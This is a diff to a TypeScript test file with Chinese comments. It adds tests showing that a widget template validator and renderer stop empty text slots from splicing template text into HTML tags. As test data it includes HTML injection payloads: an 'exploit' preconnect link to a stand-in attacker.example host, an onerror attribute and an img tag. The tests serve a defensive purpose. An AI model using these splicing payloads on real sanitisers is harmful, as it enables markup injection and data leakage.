@@ -15,6 +15,7 @@ import { createCustomAppStorage } from './storage';
 import type { CustomAppManifest, CustomAppWidget, InstalledCustomApp } from './types';
 import {
   customAppWidgetDataKey,
+  checkCustomAppWidgets,
   customAppWidgetKeeper,
   customAppWidgetKind,
   customAppWidgetKinds,
@@ -91,8 +92,10 @@ describe('manifest 里的组件', () => {
     for (const html of ['<title>{{app.mood}}</title>', '<textarea>x</textarea>', '<svg><![CDATA[x]]></svg>', '<XMP>x</XMP>']) {
       expect(errorOf([{ ...widget, html }]), html).not.toBeNull();
     }
-    // 文字里的 < 后面不是字母：浏览器也当文字
-    expect(errorOf([{ ...widget, html: '<p>1 < {{app.mood}} > 0 <{{app.note}}</p>' }])).toBeNull();
+    // 文字里的 < 后面隔着空白：浏览器也当文字
+    expect(errorOf([{ ...widget, html: '<p>1 < {{app.mood}} > 0 {{app.note}}</p>' }])).toBeNull();
+    // 紧挨着 < 或 & 的不收：文字位是空的时候会和后面的模板文字连上
+    expect(errorOf([{ ...widget, html: '<p><{{app.mood}}b>{{app.note}}</p>' }])).toMatch(/前面不能紧挨着 < 或 &/);
   });
 });
 
@@ -144,9 +147,9 @@ describe('文字位只当纯文字', () => {
     for (const el of doc.body.querySelectorAll('*')) expect(el.getAttributeNames().filter(name => name !== 'class')).toEqual([]);
   });
 
-  it('模板文字里紧挨着的 < 和值拼不出标签', () => {
+  it('模板文字里紧挨着的 < 和值拼不出标签（这种写法校验不收，这里不经校验直接填）', () => {
     const target: CustomAppWidget = { ...widget, html: '<p><{{app.mood}} src="data:image/png;base64,AA"></p>' };
-    expect(check([target]).ok).toBe(true);
+    expect(check([target]).ok).toBe(false);
     const doc = render(target, { mood: 'img', note: '' });
     expect(doc.querySelector('img')).toBeNull();
     expect(doc.querySelector('p')!.textContent).toBe('<img src="data:image/png;base64,AA">');
@@ -301,5 +304,94 @@ describe('组件下面那一行名字', () => {
     expect(appWidgetBodyBox({ w: 4, h: 1 }, m, 56)).toEqual({ width: 224, height: 56 });
     // 宽被占格卡住时高度照旧，底边仍和图标齐平
     expect(appWidgetBodyBox({ w: 1, h: 2 }, { ...m, cellH: 200 }, 56)).toEqual({ width: 76, height: 262 });
+  });
+});
+
+describe('文字位改不了标签结构', () => {
+  /**
+   * 走桌面同一条路拼出整份文档（renderWidgetTemplate），取出 body 里的那段交给浏览器的解析器读（按 body 的上下文解析，
+   * 和整份文档里 body 的解析一样，只是不用每次新建一份文档），列出每个元素的标签名和全部属性，以及整段文字。
+   */
+  const host = document.createElement('body');
+  const shape = (target: CustomAppWidget, values: Record<string, string>) => {
+    const doc = renderWidgetTemplate(fillCustomAppWidget(target, values), {}, '2x2');
+    const open = doc.indexOf('>', doc.indexOf('<body')) + 1;
+    host.innerHTML = doc.slice(open, doc.lastIndexOf('</body></html>'));
+    const elements = [...host.querySelectorAll('*')].map(el => [el.tagName, ...el.getAttributeNames().map(name => `${name}=${el.getAttribute(name)}`)].join(' '));
+    return { elements, text: host.textContent ?? '' };
+  };
+  const slotWidget = (html: string): CustomAppWidget => ({ id: 'w', name: '组件', sizes: ['2x2'], html, css: '', slots: { x: '', y: '' } });
+  const passes = (target: CustomAppWidget) => checkCustomAppWidgets([target]).ok;
+
+  it('拿空文字位把模板里的 < 和后面的文字拼成标签的写法过不了校验', () => {
+    const exploit = slotWidget('<{{app.x}}link rel=preconnect hr{{app.x}}ef=https://{{app.y}}.attacker.example>');
+    expect(passes({ ...exploit, slots: { x: '', y: 'aaa' } })).toBe(false);
+    for (const html of ['<p><{{app.x}}img src="data:image/png;base64,AA"></p>', '<p><{{app.x}}{{app.y}}b>t</b></p>', '<p>&{{app.x}}lt;</p>', '<p>&#{{app.x}}60;</p>']) {
+      expect(passes(slotWidget(html)), html).toBe(false);
+    }
+    // 文字位前面隔着空白、或者是普通文字和标签，照常能用
+    for (const html of ['<p>1 < {{app.x}} > 0</p>', '<p>a & {{app.x}}</p>', '<b>{{app.x}}</b><i>{{app.y}}</i>', '<p>x{{app.x}}y</p>']) {
+      expect(passes(slotWidget(html)), html).toBe(true);
+    }
+  });
+
+  it('就算模板没经过校验，空的文字位也不会让前后的模板文字连成标签', () => {
+    const target = slotWidget('<p><{{app.x}}img src="data:image/png;base64,AA"></p>');
+    expect(shape(target, { x: '', y: '' }).elements).toEqual(['P']);
+    expect(shape(target, { x: '', y: '' }).text).toBe('<img src="data:image/png;base64,AA">');
+  });
+
+  it('任何取值下，通过校验的模板解析出的元素和属性都和填普通文字时一样，值只出现在文字里', () => {
+    const before = ['', ' ', 'a', '<', '</', '<!', '<?', '&', '&#', '&#x', '&am', '=', '"', "'", '>', '<p>', '<p title="t">', '</p>', '<!-- c -->', '<b>x</b>', '<br>'];
+    const after = ['', ' ', 'z', 'link rel=preconnect>', 'img src="data:image/png;base64,AA">', 'p>', 'b>t</b>', '/b>', '>', '-->', ';', 'lt;', '60;', 'x3c;', '="v">', '</p>', '<i>y</i>', "'"];
+    const values = ['', ' ', '<', '/', '!', '?', 'a', 'Z', '"', "'", '=', '>', '&', '{{', '{{user.name}}', '<b>', '</div>', '<!--', '-->', '&lt;', '&#60;', 'lt;', '#60;', '<a href=x>', "' onerror=x '", 'x'.repeat(WIDGET_TEXT_MAX_LENGTH), '<!--<b>&amp;{{app.x}}'];
+    const markers = { x: 'qqmarkx', y: 'qqmarky' };
+    let combos = 0;
+    for (const lead of before) {
+      for (const tail of after) {
+        for (const body of [`${lead}{{app.x}}${tail}`, `${lead}{{app.x}}{{app.y}}${tail}`, `${lead}{{app.x}} {{app.y}}${tail}`]) {
+          const target = slotWidget(`<div>${body}</div>`);
+          if (!passes(target)) continue;
+          const plain = shape(target, markers);
+          for (const x of values) {
+            for (const y of body.includes('{{app.y}}') ? ['', '<', 'a', '&'] : ['']) {
+              const got = shape(target, { x, y });
+              const label = `${target.html} ← x=${JSON.stringify(x)} y=${JSON.stringify(y)}`;
+              expect(got.elements, label).toEqual(plain.elements);
+              expect(got.text, label).toBe(plain.text.split(markers.x).join(x).split(markers.y).join(y));
+              combos++;
+            }
+          }
+        }
+      }
+    }
+    expect(combos).toBeGreaterThan(5000);
+  });
+
+  it('填值这一道单独也守得住：只因为紧挨着 < 或 & 被校验拒掉的模板，硬填进去结构照样不变', () => {
+    const before = ['<', '<!', '<?', '&', '&#', '&#x', '&am', 'a<', '<p><'];
+    const after = ['', 'z', 'link rel=preconnect>', 'img src="data:image/png;base64,AA">', 'p>', 'b>t</b>', '/b>', '-->', ';', 'lt;', '60;', 'x3c;', '>'];
+    const values = ['', ' ', '<', '/', '!', 'a', '&', '#', 'lt;', '<b>', '{{'];
+    let combos = 0;
+    for (const lead of before) {
+      for (const tail of after) {
+        for (const body of [`${lead}{{app.x}}${tail}`, `${lead}{{app.x}}{{app.y}}${tail}`]) {
+          const target = slotWidget(`<div>${body}</div>`);
+          const result = checkCustomAppWidgets([target]);
+          if (result.ok || !result.error.includes('前面不能紧挨着')) continue;
+          const plain = shape(target, { x: 'qqmarkx', y: 'qqmarky' });
+          for (const x of values) {
+            for (const y of ['', '<', 'a']) {
+              const got = shape(target, { x, y });
+              const label = `${target.html} ← x=${JSON.stringify(x)} y=${JSON.stringify(y)}`;
+              expect(got.elements, label).toEqual(plain.elements);
+              expect(got.text, label).toBe(plain.text.split('qqmarkx').join(x).split('qqmarky').join(y));
+              combos++;
+            }
+          }
+        }
+      }
+    }
+    expect(combos).toBeGreaterThan(1000);
   });
 });
